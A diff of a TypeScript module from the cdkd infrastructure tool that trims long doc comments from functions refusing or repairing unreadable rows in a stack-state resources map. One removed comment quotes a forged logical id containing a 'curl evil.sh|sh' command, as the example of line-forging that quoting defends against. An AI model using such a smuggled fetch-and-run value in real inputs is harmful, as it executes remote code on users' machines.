@@ -1,8 +1,3 @@
-/**
- * The ENTRY class (a `resources` row that is not an object or carries no `resourceType`) and the per-entry `attributes` map.
- *
- * Part of `src/state/malformed-resources-bag.ts`, which re-exports every public name here.
- */
 import { CdkdError } from '../../utils/error-handler.js';
 import { markNonRetryable } from '../../deployment/retryable-errors.js';
 import type { LockRecoveryContext } from '../lock-contention-message.js';
@@ -18,31 +13,9 @@ import { stackClause, inspectCommand, inspectClause } from './inspect-command.js
 import { SURVIVOR_THIRD_WAY_OUT, orphanRefusal } from './orphan-refusal.js';
 import { malformedStateDiagnosis } from './resources.js';
 
-/**
- * How many unreadable logical ids a message names before summarizing. Read by
- * every builder that names ids — the refusal below, `namedEntriesClause` and
- * `malformedOrphanRecordsWarning` — so "the refusal below" was the count of
- * readers at the time it was written, not a scope.
- *
- * Five rather than the ten the `cdkd export` baseline report uses: this text
- * already carries the remedy command, and that command has to stay on the
- * reader's screen (the reason {@link safeIdentifier} caps a name at all).
- */
 export const NAMED_UNREADABLE_ENTRIES = 5;
 
-/**
- * The logical ids of every `resources` ENTRY that is not a readable object.
- *
- * A DIFFERENT shape from the unreadable BAG the rest of this module is about,
- * and one {@link hasReadableResources} says nothing about: it tests the bag, so
- * `{"resources": {"R": null}}` passes it and the `null` surfaces one
- * dereference later (issue go-to-k/cdkd#3018 items 1 and 2). Returns `[]` for an
- * unreadable BAG rather than inventing ids from it — a string bag would
- * otherwise yield one "id" per character. That makes the two refusals
- * ORDER-INDEPENDENT rather than ordered: whichever runs first, an unreadable
- * bag leaves this one silent and is caught by {@link refuseMalformedState}.
- * What a caller must not do is take only this one.
- */
+/** Returns [] for an unreadable bag, so callers must check the bag too. */
 export function unreadableResourceEntries(state: StackState): readonly string[] {
   if (!hasReadableResources(state)) return [];
   return Object.entries(state.resources)
@@ -51,25 +24,8 @@ export function unreadableResourceEntries(state: StackState): readonly string[] 
 }
 
 /**
- * Can this ENTRY be read as a resource record at all?
- *
- * Object-ness is NOT the whole question, and taking {@link isReadableBag} for
- * the answer left a shape crashing one line past the guard: `{"R": {}}` is an
- * object, so it passed, and then `resource.resourceType.startsWith(...)` threw
- * — the same bare `TypeError` the `null` entry beside it no longer produces.
- * `resourceType` is the one field every reader of an entry touches before any
- * other (the Custom-Resource routing, the provider lookup, the skip list), so
- * it is the field that decides whether the row can be read at all.
- *
- * Deliberately NOT a widening of {@link isReadableBag}. That predicate answers
- * a question about CONTAINERS — the bag, and the four rendered containers
- * go-to-k/cdkd#3187 added — and a resource-shaped test there would refuse an
- * `outputs` map for having no `resourceType`.
- *
- * It stops at `resourceType` rather than checking `physicalId` or `properties`
- * too, and the message this feeds says only what it checks: a row with a type
- * but no physical id IS readable here, fails per-resource where it is used, and
- * is reported by that command in its own terms.
+ * Checks only `resourceType` by design: a row without `physicalId` fails per resource where it is
+ * used.
  */
 export function isReadableResourceEntry(entry: unknown): boolean {
   return (
@@ -78,56 +34,13 @@ export function isReadableResourceEntry(entry: unknown): boolean {
 }
 
 /**
- * For a command that READS each resource record and WRITES the bag back: refuse
- * the record naming the entries it could not read.
- *
- * **Deliberately NOT folded into {@link refuseMalformedState}**, and the reason
- * is behavioural rather than tidiness: folding it would decide, for every one of
- * that function's callers at once, that ANY unreadable row blocks the whole
- * command — a call none of them has made. `cdkd rollback` is the counter-example
- * that settles it: its executor reaches a record by logical id and treats a
- * falsy one as `skip-already-done`, so an unrelated broken row costs it nothing
- * and refusing would stop the command documented as the way to UNWIND a stack
- * whose state is already suspect. The other callers (`cdkd import`,
- * `cdkd orphan`, `cdkd scrub`) each owe their own classification; `cdkd orphan`
- * answers through its own entry point on this class,
- * {@link refuseMalformedResourceEntriesForOrphan}, scoped to the records its
- * save keeps (go-to-k/cdkd#3350).
- *
- * So the entry rule is OPT-IN, taken by a flow that dereferences EVERY entry and
- * writes the record back.
- *
- * REFUSE rather than skip, at both sites that take it — `cdkd state
- * refresh-observed`, and `cdkd drift` under `--accept` / `--revert` — because
- * each is a WRITER. Skipping would report a clean run (`N refreshed, M
- * unsupported`; `N resources checked`) with the corrupt entries invisible and
- * then save the record back, so the ONE thing the user could have acted on
- * would be the thing the run did not say. Naming them costs nothing a skip
- * would have preserved either: both refusals happen before this stack's lock
- * and before any AWS read of it, so no partial work on it is thrown away.
- *
- * PER STACK, which is why the message says so — and the callers reach a
- * multi-stack refusal differently. `cdkd state refresh-observed` checks every
- * target's shape before it saves any, so a record ALREADY malformed stops the
- * run before a write; only one edited between that check and its own refresh
- * reaches this call after the stacks ahead of it were saved. `cdkd drift --all`
- * collects every stack's report before either writer runs. The message cannot
- * tell which case it is in, so it claims only what holds for both.
- *
- * That is not an argument that a skip is always wrong — the read-only twin
- * {@link repairMalformedResourceEntriesForReadOnly} does exactly that, for
- * plain `cdkd drift` and `cdkd diff`, and warns. What makes the difference is
- * the WRITE, not the shape.
- *
- * Unlike {@link repairMalformedResourcesForReadOnly} this never mutates: the
- * entries stay exactly as stored, which is what keeps the record's own evidence
- * intact for whoever inspects it next.
+ * Opt-in, not part of refuseMalformedState: `cdkd rollback` must not be blocked by an unrelated
+ * broken row.
  */
 export function refuseMalformedResourceEntries(
   state: StackState,
   stackName: string,
   region: string,
-  /** See {@link malformedResourceEntriesRefusalMessage}. */
   recovery?: LockRecoveryContext
 ): void {
   const unreadable = unreadableResourceEntries(state);
@@ -138,27 +51,7 @@ export function refuseMalformedResourceEntries(
   );
 }
 
-/**
- * For a READ-ONLY command: drop every entry {@link unreadableResourceEntries}
- * names, so the command can report on the rest, and return what it dropped so
- * the caller can warn.
- *
- * The entry-level twin of {@link repairMalformedResourcesForReadOnly}, and it
- * makes the same trade for the same reason: a command that cannot WRITE cannot
- * launder anything, and reporting on the readable resources beats aborting on
- * the first unreadable one. It is a DROP rather than a repair-to-`{}` because
- * there is no empty `ResourceState` that would be honest — a record with no
- * `resourceType` and no `physicalId` names no AWS resource — so the entry leaves
- * the working copy entirely and the caller says so.
- *
- * Call it AFTER {@link repairMalformedResourcesForReadOnly}: an unreadable BAG
- * has no entries to drop, and {@link unreadableResourceEntries} deliberately
- * returns `[]` for one rather than inventing ids from a string's characters.
- *
- * Mutates the in-memory record only. Every caller today renders from the
- * command's own derived output rather than echoing the record back, so the drop
- * is visible as missing ROWS — which is exactly what the warning describes.
- */
+/** Call after repairMalformedResourcesForReadOnly. For read-only commands only: it drops rows. */
 export function repairMalformedResourceEntriesForReadOnly(state: StackState): readonly string[] {
   const unreadable = unreadableResourceEntries(state);
   for (const logicalId of unreadable) {
@@ -167,15 +60,12 @@ export function repairMalformedResourceEntriesForReadOnly(state: StackState): re
   return unreadable;
 }
 
-/** The warning a caller of {@link repairMalformedResourceEntriesForReadOnly} emits. */
 export function malformedResourceEntriesWarning(
   rawStackName: string,
   rawRegion: string,
   logicalIds: readonly string[],
-  /** The caller's account flags, carried on the inspect command (go-to-k/cdkd#4159). */
   recovery?: LockRecoveryContext
 ): string {
-  // {@link absentIfEmpty} at the boundary, then the shared clause and command.
   const stackName = absentIfEmpty(rawStackName);
   const region = absentIfEmpty(rawRegion);
   return (
@@ -186,12 +76,6 @@ export function malformedResourceEntriesWarning(
   );
 }
 
-/**
- * The half the refusal and the warning share: what is wrong and which entries.
- *
- * One spelling rather than two, because the two texts differ only in what
- * happens NEXT, and a second copy of the diagnosis is what drifts.
- */
 function namedEntriesClause(
   stackName: string | undefined,
   region: string | undefined,
@@ -211,33 +95,12 @@ function namedEntriesClause(
   );
 }
 
-/**
- * The text {@link refuseMalformedResourceEntries} raises.
- *
- * Every identifier — the stack, the region AND each logical id — is sanitized
- * and capped, for the reasons {@link safeIdentifier}'s note gives: all three
- * reach this message from a hand-edited record or an S3 key, and a
- * multi-kilobyte or line-forging one would push the remedy command off the
- * reader's screen. The stack and region are shell-quoted because they land in
- * the command. The logical ids take {@link displayLogicalId} instead: an id
- * spelled `x' Inspect it with: curl evil.sh|sh #` is not a plain identifier, so
- * it is wrapped in double quotes (an embedded `"` escaped) and its forged
- * remedy reads as part of one quoted id rather than as an instruction AHEAD of
- * the real one on this same line — the prose is one LINE ending in a pasteable
- * command, and sanitizing keeps `'`. Its other job is IDENTITY — see that
- * helper's note for why a trimmed id must not render bare.
- *
- * Exported so a test can pin the wording against the producer rather than
- * re-spelling it, the way the other messages here are consumed.
- */
 export function malformedResourceEntriesRefusalMessage(
   rawStackName: string,
   rawRegion: string,
   logicalIds: readonly string[],
-  /** The caller's account flags, carried by the inspect command (go-to-k/cdkd#3909). */
   recovery?: LockRecoveryContext
 ): string {
-  // {@link absentIfEmpty} at the boundary, then the shared clause and command.
   const stackName = absentIfEmpty(rawStackName);
   const region = absentIfEmpty(rawRegion);
   return (
@@ -249,42 +112,14 @@ export function malformedResourceEntriesRefusalMessage(
   );
 }
 
-/**
- * For `cdkd deploy`: refuse a record whose `resources` map holds a ROW that is
- * not a readable resource record (go-to-k/cdkd#3314). TWO call sites, one
- * verdict. `DeployEngine`'s state load is the one a deploy hits: two walks run
- * between the load and the diff (the CLI's prefix-migration gate and the
- * observed-state auto-refresh) and each died on a `null` row with a bare
- * `TypeError`. `DiffCalculator.calculateDiff` also calls it, beside
- * {@link refuseMalformedResourceProperties}, because that is where the verdict
- * is made. Any other caller of the diff that forgets gets the refusal.
- *
- * The harm is the diff's verdict, not a save. The diff looks up each template
- * resource by logical id, so a `null` (or any non-object) row reads as "not in
- * state" and is planned as a CREATE. That either collides with the live
- * resource's name or creates a SECOND copy and orphans the first. A row with no
- * `resourceType` compares unequal to the template's type, so it is planned as a
- * TYPE CHANGE, which is a replacement.
- *
- * A third entry point on the ENTRY class rather than a call to
- * {@link refuseMalformedResourceEntries}, whose text is false here. That text
- * says "Nothing was locked", but the deploy holds its lock at both sites. Same
- * predicate, so the verdict cannot diverge.
- *
- * The engine passes its own resolved stack and region. `calculateDiff` holds no
- * trusted pair and passes neither (see {@link stackClause}).
- */
 export function refuseMalformedResourceEntriesForDeploy(
   state: StackState,
   stackName: string | undefined,
   region: string | undefined,
-  /** The caller's account flags, carried on the inspect command (go-to-k/cdkd#4159). */
   recovery?: LockRecoveryContext
 ): void {
   const unreadable = unreadableResourceEntries(state);
   if (unreadable.length === 0) return;
-  // `markNonRetryable` for the reason `refuseMalformedResourceProperties`
-  // carries it: a nested child's deploy runs inside the parent's `withRetry`.
   throw markNonRetryable(
     new CdkdError(
       malformedDeployResourceEntriesRefusalMessage(stackName, region, unreadable, recovery),
@@ -293,16 +128,10 @@ export function refuseMalformedResourceEntriesForDeploy(
   );
 }
 
-/**
- * The text {@link refuseMalformedResourceEntriesForDeploy} raises. Like
- * {@link malformedResourcePropertiesRefusalMessage}, it must be true under
- * `--dry-run` too, since the dry-run return comes after the diff.
- */
 export function malformedDeployResourceEntriesRefusalMessage(
   rawStackName: string | undefined,
   rawRegion: string | undefined,
   logicalIds: readonly string[],
-  /** The caller's account flags, carried on the inspect command (go-to-k/cdkd#4159). */
   recovery?: LockRecoveryContext
 ): string {
   const stackName = absentIfEmpty(rawStackName);
@@ -320,51 +149,11 @@ export function malformedDeployResourceEntriesRefusalMessage(
   );
 }
 
-/**
- * For `cdkd destroy` / `cdkd state destroy`: refuse a record whose `resources`
- * map holds a ROW that is not a readable resource record (go-to-k/cdkd#3202).
- *
- * The ENTRY twin of {@link refuseMalformedResourcesForDestroy}, and a fourth
- * entry point on the class rather than a call to
- * {@link refuseMalformedResourceEntries}: that text describes saving a REBUILT
- * map back over the record, and a destroy's saves are the shrinking snapshots
- * of what is left after each delete — its purpose is the delete of what the
- * map names, and then of the record. Same predicate, so the verdict cannot
- * diverge.
- *
- * CALL IT beside the bag guard, above the first read of any row, and again on
- * the record the fast path re-reads under the lock. The runner reads
- * `resource.resourceType` on every row — the "Resources to be deleted" listing
- * above the confirmation prompt, then the template it builds for the
- * dependency graph, the type index behind the implicit delete order, and the
- * delete itself after the lock — and validates none of them. Measured through
- * `runDestroyForStack` with the refusal removed
- * (`tests/unit/cli/destroy-runner-malformed-entries.test.ts`, 2026-09-25): a
- * `null` row throws a bare `TypeError` out of that listing, before the prompt
- * and the lock; a `false`, `0` or `''` row is FALSY at the delete loop's
- * `if (!resource)` guard, warned as `not found in state, skipping`, and the
- * run then removes the record with that row's resource still live and success
- * reported; a string, a list, or an object with no resource type is listed
- * with an empty type — `displaySafe(undefined)` renders `''`, so the row reads
- * `- Bad ()` — then, unless its own `deletionPolicy` takes the retention
- * branch first, ROUTED on `resourceType: undefined` (an object whose type is a
- * NUMBER is routed on the number) and handed to `delete` with a physical id
- * nothing checked — with a stub provider that answers, the run counted the row
- * DELETED, removed the record, and reported success having deleted nothing for
- * it. The real registry's type lookup throws on an undefined type, which the
- * per-resource handler logs as `Failed to delete <row>` with a `TypeError` that
- * says nothing about the record, after every readable row not retained was
- * deleted.
- *
- * `markNonRetryable` for the reason its bag twin carries it: the verdict comes
- * from a persisted record no retry can change, and `NestedStackProvider.delete`
- * reaches this runner inside the parent's `withRetry`.
- */
+/** Call above the first read of any row, and again on the record re-read under the lock. */
 export function refuseMalformedResourceEntriesForDestroy(
   state: StackState,
   stackName: string,
   region: string,
-  /** See {@link malformedDestroyResourceEntriesRefusalMessage}. */
   recovery?: LockRecoveryContext
 ): void {
   const unreadable = unreadableResourceEntries(state);
@@ -378,24 +167,15 @@ export function refuseMalformedResourceEntriesForDestroy(
 }
 
 /**
- * The text {@link refuseMalformedResourceEntriesForDestroy} raises.
- *
- * Read-only remedy, so it ends ON the inspect command (go-to-k/cdkd#3516). It
- * does NOT offer the `cdkd state orphan` template its bag twin does: that
- * template answers "the whole list is unreadable, and proceeding tears nothing
- * down either", while here every OTHER row is readable and, on every arm but
- * the `null` one, a forced run would delete those resources (the ones no
- * policy retains) around this row — so the honest next step is the repair, not
- * the record's removal.
+ * Do not offer the `state orphan` template here: the other rows are readable, so the next step is
+ * repairing the record, not removing it.
  */
 export function malformedDestroyResourceEntriesRefusalMessage(
   rawStackName: string,
   rawRegion: string,
   logicalIds: readonly string[],
-  /** The caller's account flags, carried by the inspect command (go-to-k/cdkd#3909). */
   recovery?: LockRecoveryContext
 ): string {
-  // {@link absentIfEmpty} at the boundary, then the shared clause and command.
   const stackName = absentIfEmpty(rawStackName);
   const region = absentIfEmpty(rawRegion);
   return (
@@ -416,41 +196,14 @@ export function malformedDestroyResourceEntriesRefusalMessage(
 }
 
 /**
- * For a SELECTIVE `cdkd import`: refuse a record whose `resources` map holds a
- * row that is not a readable resource record AND that this merge does not
- * re-import (go-to-k/cdkd#3202, maintainer review M1).
- *
- * SCOPED like {@link refuseMalformedResourceEntriesForOrphan}: the rows named
- * by `--resource` / `--resource-mapping` are REPLACED by `buildStackState`
- * from the provider's answer, so `cdkd import S --resource Bad=<id> --force`
- * over a `null` `Bad` row is the repair of that row and must not be refused —
- * a record-wide refusal would close a recovery route (go-to-k/cdkd#3159). What
- * a selective merge copies AS IT STANDS is every row it does NOT re-import,
- * and those are the rows this refuses.
- *
- * The shared text holds here: `cdkd import` takes its lock and reads AWS
- * below this call, and the harm it names — saving a record that reports a
- * clean run over rows nothing could read — is exactly the merge's. Whole-stack
- * and `--migrate-from-cloudformation` imports replace the whole map and take
- * no PRE-FLIGHT entry guard; the assembled-map check below still runs for them
- * and passes by construction, since their map starts from `{}` and holds only
- * rows a successful import built.
- *
- * The exemption is a PROMISE the run has yet to keep: a listed row is replaced
- * only when its provider import SUCCEEDS (`buildStackState` skips every other
- * outcome and the merge keeps the stored row), so the ASSEMBLED map is checked
- * again by {@link refuseMalformedResourceEntriesForImportSave} before anything
- * reads a row of it or saves it.
- *
- * NOT `markNonRetryable`: its ONE caller raises from the command body with no
- * `withRetry` around it (the module fence names it under `UNMARKED`).
+ * Re-imported rows are exempt (that is their repair), but only a successful import replaces one,
+ * so re-check before save.
  */
 export function refuseMalformedResourceEntriesForImport(
   state: StackState,
   reimportedLogicalIds: readonly string[],
   stackName: string,
   region: string,
-  /** See {@link malformedResourceEntriesRefusalMessage}. */
   recovery?: LockRecoveryContext
 ): void {
   const reimported = new Set(reimportedLogicalIds);
@@ -462,30 +215,10 @@ export function refuseMalformedResourceEntriesForImport(
   );
 }
 
-/**
- * For a SELECTIVE `cdkd import`, on the map `buildStackState` ASSEMBLED: refuse
- * if any row is still unreadable (go-to-k/cdkd#3202, Codex review of round 1
- * on go-to-k/cdkd#3758).
- *
- * The pre-flight above exempts the rows the run was asked to re-import, and
- * that exemption holds only for a row whose provider import SUCCEEDED — the
- * merge keeps the stored row for a listed id whose import failed or was
- * skipped, so `--resource Bad=<id>` over a `null` `Bad` that the provider
- * could not import would otherwise save the `null` back (a typeless row) or
- * crash in the property resolution one step later (a `null` one). Every
- * unreadable row left at this point IS such a row — an unlisted one was
- * refused pre-flight — which is what the text says.
- *
- * Own text rather than the shared one: at this point the lock is held and the
- * listed rows' AWS imports have run, so "Nothing was locked, read from AWS"
- * is false, while "nothing was WRITTEN for this stack" still holds — the save
- * is below. NOT `markNonRetryable`, for the reason its pre-flight twin is not.
- */
 export function refuseMalformedResourceEntriesForImportSave(
   state: StackState,
   stackName: string,
   region: string,
-  /** See {@link malformedImportUnrepairedEntriesRefusalMessage}. */
   recovery?: LockRecoveryContext
 ): void {
   const unreadable = unreadableResourceEntries(state);
@@ -496,18 +229,12 @@ export function refuseMalformedResourceEntriesForImportSave(
   );
 }
 
-/**
- * The text {@link refuseMalformedResourceEntriesForImportSave} raises. Read-only
- * remedy, so it ends ON the inspect command (go-to-k/cdkd#3516).
- */
 export function malformedImportUnrepairedEntriesRefusalMessage(
   rawStackName: string,
   rawRegion: string,
   logicalIds: readonly string[],
-  /** The caller's account flags, carried by the inspect command (go-to-k/cdkd#3909). */
   recovery?: LockRecoveryContext
 ): string {
-  // {@link absentIfEmpty} at the boundary, then the shared clause and command.
   const stackName = absentIfEmpty(rawStackName);
   const region = absentIfEmpty(rawRegion);
   return (
@@ -521,40 +248,12 @@ export function malformedImportUnrepairedEntriesRefusalMessage(
   );
 }
 
-/**
- * The text `cdkd scrub` raises on a REAL run over a readable `resources` map
- * holding a row it cannot read (go-to-k/cdkd#3202). Scrub raises its own
- * exit-2 class around it, the way it does around
- * {@link malformedStateRefusalMessage} for the bag, so there is no `refuse*`
- * entry point here — and the SHARED entry text is not borrowed because two of
- * its claims are false at scrub's load: the lock is already held there, and the
- * consequence is not a clean run over a skipped row but a SAVED one.
- *
- * Measured through `scrubStack` with the refusal removed
- * (`tests/unit/cli/commands/scrub-malformed-and-nameless.test.ts`, 2026-09-25),
- * three outcomes by shape and bookkeeping. The rewrite runs only once the
- * STACK recorded any secret at all, and positions every row the template
- * still declares with `Properties`: so a `null` row the template positions
- * throws a bare `TypeError` at `record.properties` under the lock as soon as
- * any resource or output in the stack recorded a secret; with no secret
- * recorded anywhere the run returns before the rewrite and reports the stack
- * CLEAN; a `null` row the template no longer declares is copied into the
- * rebuilt map AS IT STANDS and SAVED when another record changed; and an
- * object with no resource type is rewritten and saved still typeless. A
- * PRIMITIVE the template positions takes a fourth arm, read from the rewrite
- * rather than driven: `{ ...record, properties }` spreads a string into one
- * key per character and a number into nothing, so it is saved back as an
- * object that never was one. Every arm is a WRITER acting on a row it could
- * not read.
- */
 export function malformedScrubResourceEntriesRefusalMessage(
   rawStackName: string,
   rawRegion: string,
   logicalIds: readonly string[],
-  /** The caller's account flags, carried on the inspect command (go-to-k/cdkd#4159). */
   recovery?: LockRecoveryContext
 ): string {
-  // {@link absentIfEmpty} at the boundary, then the shared clause and command.
   const stackName = absentIfEmpty(rawStackName);
   const region = absentIfEmpty(rawRegion);
   return (
@@ -572,25 +271,11 @@ export function malformedScrubResourceEntriesRefusalMessage(
   );
 }
 
-/**
- * The `resources` twin of {@link malformedLocalOutputsWarning}, for
- * `S3LocalStateProvider.load` (go-to-k/cdkd#3202).
- *
- * A separate text from {@link malformedResourcesWarning} because the
- * consequence differs: that one says "this command's output describes zero
- * resources", and a `cdkd local` run has no such output — what an EMPTY map
- * costs it is every `Ref` / `Fn::GetAtt` in a Lambda's environment resolving
- * to nothing and being dropped, and a bare `--assume-role` falling back to the
- * developer's credentials, each of which the run also does for a record that
- * genuinely holds no resources. Read-only for the reason its `outputs` twin
- * records: `cdkd local` writes no `state.json`.
- */
 export function malformedLocalResourcesWarning(
   rawStackName: string,
   rawRegion: string,
   recovery?: LockRecoveryContext
 ): string {
-  // {@link absentIfEmpty} at the boundary, then the shared clause and command.
   const stackName = absentIfEmpty(rawStackName);
   const region = absentIfEmpty(rawRegion);
   return (
@@ -604,23 +289,12 @@ export function malformedLocalResourcesWarning(
   );
 }
 
-/**
- * The ENTRY half of {@link malformedLocalResourcesWarning}: the rows
- * `repairMalformedResourceEntriesForReadOnly` dropped from the record a
- * `cdkd local` run loads (go-to-k/cdkd#3202).
- *
- * A separate text from {@link malformedResourceEntriesWarning} for the reason
- * the bag twin is separate from its: "this command's output describes the
- * remaining resources only" names an output a local run does not have.
- */
 export function malformedLocalResourceEntriesWarning(
   rawStackName: string,
   rawRegion: string,
   logicalIds: readonly string[],
-  /** The caller's account flags, carried on the inspect command (go-to-k/cdkd#4159). */
   recovery?: LockRecoveryContext
 ): string {
-  // {@link absentIfEmpty} at the boundary, then the shared clause and command.
   const stackName = absentIfEmpty(rawStackName);
   const region = absentIfEmpty(rawRegion);
   return (
@@ -634,35 +308,7 @@ export function malformedLocalResourceEntriesWarning(
   );
 }
 
-/*
- * `cdkd orphan`'s guards over what its save KEEPS beyond a survivor's
- * `properties` map (go-to-k/cdkd#3350, go-to-k/cdkd#3345, go-to-k/cdkd#3344).
- *
- * The command rewrites and SAVES the record, so each is a refusal, raised at
- * the load beside {@link refuseMalformedResourcePropertiesForOrphan} and above
- * the `--dry-run` return, for the reasons that one's note records. Each shares
- * that refusal's remedy half through {@link orphanRefusal} and states its own
- * harm, measured through the real `rewriteResourceReferences`.
- *
- * NOT `markNonRetryable`, for the reason that sibling is not: the one caller
- * raises from the command body, with no `withRetry` around it.
- */
-
-/**
- * For `cdkd orphan`: refuse a record whose SURVIVING `resources` entries are
- * not readable resource records (go-to-k/cdkd#3350).
- *
- * The ENTRY class's predicate ({@link unreadableResourceEntries}), scoped to
- * the survivors exactly as the `properties` refusal is: an entry this run
- * DROPS is never saved, and `cdkd orphan` over the damaged record is the way
- * out of it, so the orphan set is subtracted. The drop is safe because the
- * rewriter will not RESOLVE a reference through an unreadable orphaned record —
- * it reports the site as unresolvable instead (`src/analyzer/orphan-rewriter.ts`).
- *
- * A second entry point on the class rather than a widening of
- * {@link refuseMalformedResourceEntries}, whose text says nothing was LOCKED —
- * false here, where the lock is taken before the load — and names no way out.
- */
+/** Scoped to survivors: orphaning a damaged entry is the way out of it. */
 export function refuseMalformedResourceEntriesForOrphan(
   state: StackState,
   removedLogicalIds: readonly string[],
@@ -679,20 +325,6 @@ export function refuseMalformedResourceEntriesForOrphan(
   );
 }
 
-/**
- * The text {@link refuseMalformedResourceEntriesForOrphan} raises.
- *
- * **This is the one container the save RESHAPES**, so the `properties`
- * refusal's "carried through VERBATIM" must not be borrowed. Measured through
- * the real rewrite, which rebuilds each kept record as
- * `{ ...resource, properties, dependencies }`: `"abcdef"` saved as
- * `{"0":"a",…,"5":"f","dependencies":[]}`, `5` and `true` as
- * `{"dependencies":[]}` (no `physicalId` at all), `[{"Ref":"O"}]` as
- * `{"0":{"Ref":"O"},"dependencies":[]}` with the reference to the orphan left
- * UNREWRITTEN — the failure this command exists to prevent — and `null` threw
- * `Cannot read properties of null`. An object with no `resourceType` is the
- * one shape carried as it stands.
- */
 export function malformedOrphanResourceEntriesRefusalMessage(
   rawStackName: string | undefined,
   rawRegion: string | undefined,
@@ -717,26 +349,11 @@ export function malformedOrphanResourceEntriesRefusalMessage(
   );
 }
 
-/**
- * Whether an ENTRY's `attributes` map — the `Fn::GetAtt` cache — can be read.
- *
- * ABSENT IS READABLE: the field is optional on `ResourceState` and plenty of
- * records carry none. `null` is NOT, the split {@link hasReadableOutputs}
- * draws for its own container: the resolver's cached-attribute read gates on
- * `!== undefined` and then indexes the map, so a `null` passes the gate and a
- * string or a list answers for keys it does not hold.
- */
 export function hasReadableAttributes(entry: unknown): boolean {
   const attributes = (entry as { attributes?: unknown }).attributes;
   return attributes === undefined || isReadableBag(attributes);
 }
 
-/**
- * The logical ids whose `resources` entry carries an `attributes` map that
- * cannot be read (go-to-k/cdkd#3345). Like {@link unreadableResourcePropertyBags}
- * it skips an entry that is not an object — that is the ENTRY class's to name —
- * and returns `[]` for an unreadable bag.
- */
 export function unreadableResourceAttributeBags(state: StackState): readonly string[] {
   if (!hasReadableResources(state)) return [];
   return Object.entries(state.resources)
@@ -744,13 +361,6 @@ export function unreadableResourceAttributeBags(state: StackState): readonly str
     .map(([logicalId]) => logicalId);
 }
 
-/**
- * For `cdkd orphan`: refuse a record whose SURVIVING entries carry an
- * unreadable `attributes` map (go-to-k/cdkd#3345). Scoped to the survivors for
- * the reason {@link refuseMalformedResourceEntriesForOrphan} is; an ORPHANED
- * entry's map is the `--force` cache, and the rewriter reads that one as
- * holding nothing instead of indexing it.
- */
 export function refuseMalformedResourceAttributesForOrphan(
   state: StackState,
   removedLogicalIds: readonly string[],
@@ -767,15 +377,6 @@ export function refuseMalformedResourceAttributesForOrphan(
   );
 }
 
-/**
- * The text {@link refuseMalformedResourceAttributesForOrphan} raises.
- *
- * Measured through the real rewrite: `"abcdef"`, `5`, `0`, `""`, `false` and
- * `null` are carried into the save byte for byte (the falsy ones skip
- * `rewriteValue` and survive through the spread), and `[{"Ref":"O"}]` is
- * WALKED, coming back `["<physical id>"]` — a rewrite recorded into a container
- * that is still not a map, the `properties` refusal's list case one field over.
- */
 export function malformedOrphanResourceAttributesRefusalMessage(
   rawStackName: string | undefined,
   rawRegion: string | undefined,
